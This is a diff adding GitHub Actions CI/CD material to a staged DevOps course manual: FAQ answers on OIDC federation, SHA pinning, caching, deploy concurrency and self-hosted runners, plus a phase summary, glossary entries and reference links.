+3. **Why use AWS OIDC instead of `AWS_ACCESS_KEY_ID`/`AWS_SECRET_ACCESS_KEY`?** Short-lived JWT exchanged via STS (`AssumeRoleWithWebIdentity`, 15–60m TTL), zero static secrets to leak/rotate, fine-grained IAM trust scoped to exact `repo` + `environment`.
+4. **Why pin third-party actions to a 40-char commit SHA?** Branch/major tags (`@v4`) are mutable and can be force-pushed after maintainer account compromise; SHAs are immutable content hashes (updated cleanly via Dependabot).
+5. **Artifacts vs. Cache?** Cache (`actions/cache@v6`) accelerates *re-downloadable deps* (miss must be non-fatal); Artifacts (`upload-artifact@v4+`) transfer *built outputs/reports* across jobs or retention windows.
+6. **Why set `cancel-in-progress: false` for Terraform/deploys?** Killing a runner mid-`terraform apply` leaves locked state and half-created cloud resources; queue deploys sequentially instead!
+7. **GitHub Actions vs. Jenkins?** GHA wins for GitHub-hosted cloud-native orgs (zero control-plane maintenance, native OIDC/Rulesets/CodeQL); Jenkins fits air-gapped on-prem, non-GitHub VCS, or heavy legacy Groovy investments. Hybrid setups use GHA for PR CI and Jenkins strictly for legacy releases.
+8. **Why do path filters break required Ruleset checks?** Skipping the workflow leaves the required check permanently pending on doc-only PRs. Use a lightweight always-running summary job (`if: always()`)!
+9. **Self-hosted runner #1 rule?** Ephemeral single-job VMs/ARC pods only, private repos only, runner `>= 2.327.1` for Node 24 actions, zero shared caches between untrusted PRs and prod deploys.
+10. **What does `actions/attest-build-provenance@v4` produce?** Cryptographically signed SLSA build provenance attestations binding an image/artifact digest to the exact repo, commit SHA, and workflow—verifiable before production admission (Phase 15!).
+
+---
+
+<!-- SOURCE: chapters/phase_07_github_actions/11_phase07_summary_and_references.md -->
+
+# Phase 07 Summary, Checkpoints, and Handoff to Phase 08
+
+- **All 9 subsections (A–I) & all 8 practical workflows completed** (`actions/checkout@v7`, `setup-java@v6`, `setup-python@v7`, `setup-node@v7`, `cache@v6`, `codeql-action@v4`, `attest-build-provenance@v4`, AWS OIDC, Helm atomic, Terraform, AI/ML CI, enterprise multi-env, GHA vs Jenkins 11-dimension comparison).
+- **Project Suite:** `projects/phase-07-github-actions/` (8 workflows + composite action + security linter + negative injection tests).
+- **Handoff to Phase 08:** **Phase 08 — Jenkins and Enterprise CI/CD Engineering** covers self-hosted controller/agent architecture, Declarative & Scripted `Jenkinsfile`, Shared Libraries, credentials, distributed Docker/Kubernetes agents, and enterprise microservice pipelines!
+
+Reply **`CONTINUE TO PHASE 08`** when ready.
+
+---
+
 <!-- SOURCE: appendices/01_glossary.md -->
 
 # Appendix A — Glossary of Terms
 
-*(Maintained progressively across all 20 phases. Entries below cover Front Matter through Phase 06.)*
+*(Maintained progressively across all 20 phases. Entries below cover Front Matter through Phase 07.)*
 
 | Term | Definition | Phase |
 | :--- | :--- | :---: |
@@ -5259,6 +5648,12 @@ Reply **`CONTINUE TO PHASE 07`** when ready.
 | **JUnit `6.1.3`** | Current unified JUnit major generation (Java 17+ baseline) aligning Platform, Jupiter, and Vintage versions. | 06 |
 | **SCA (Software Composition Analysis)** | Automated scanning of direct and transitive dependencies for known CVEs and license risks (e.g., Trivy `fs`, OWASP Dependency-Check). | 06 |
 | **Testcontainers** | Library launching disposable real Docker services (PostgreSQL, Redis, Kafka) during integration tests (`*IT.java`). | 06 |
+| **Artifact Attestation** | Cryptographic SLSA provenance statement (via `actions/attest-build-provenance@v4` / `actions/attest`) proving which repo/commit/workflow built an artifact. | 07 |
+| **Composite Action** | Reusable bundle of sequential shell/action steps (`action.yml`) invoked inside a single GitHub Actions job. | 07 |
+| **OIDC Federation** | Keyless short-lived cloud auth exchanging a signed GitHub JWT (`id-token: write`) for temporary AWS STS credentials instead of static access keys. | 07 |
+| **"Pwn Request"** | Supply-chain exploit where `pull_request_target`/`workflow_run` checks out untrusted fork PR code with elevated secrets/write tokens. | 07 |
+| **Reusable Workflow (`workflow_call`)** | Parameterized multi-job GitHub Actions pipeline shared across repositories with explicit inputs, outputs, and secrets. | 07 |
+| **SHA Pinning** | Referencing third-party GitHub Actions by immutable 40-char commit SHA rather than mutable `@vX` tags to stop supply-chain hijacks. | 07 |
 
 ---
 
@@ -5329,3 +5724,10 @@ Reply **`CONTINUE TO PHASE 07`** when ready.
 - **JaCoCo (`0.8.16`):** https://www.jacoco.org/jacoco/trunk/doc/
 - **SonarQube Server (`2026.5 LTA` / `2026.6`):** https://docs.sonarsource.com/
 - **Testcontainers:** https://testcontainers.com/
+
+## Phase 07 — GitHub Actions CI/CD Engineering
+
+- **GitHub Actions Documentation:** https://docs.github.com/en/actions
+- **Security Hardening for GitHub Actions (OIDC, `pull_request_target`, SHA pinning):** https://docs.github.com/en/actions/security-for-github-actions
+- **Core Actions (Dec 2026 majors):** `actions/checkout@v7`, `actions/setup-java@v6`, `actions/setup-python@v7`, `actions/setup-node@v7`, `actions/cache@v6`, `github/codeql-action@v4`, `actions/attest-build-provenance@v4`
+- **AWS IAM OIDC Provider Setup:** https://docs.github.com/en/actions/security-for-github-actions/security-hardening-your-deployments/configuring-openid-connect-in-amazon-web-services
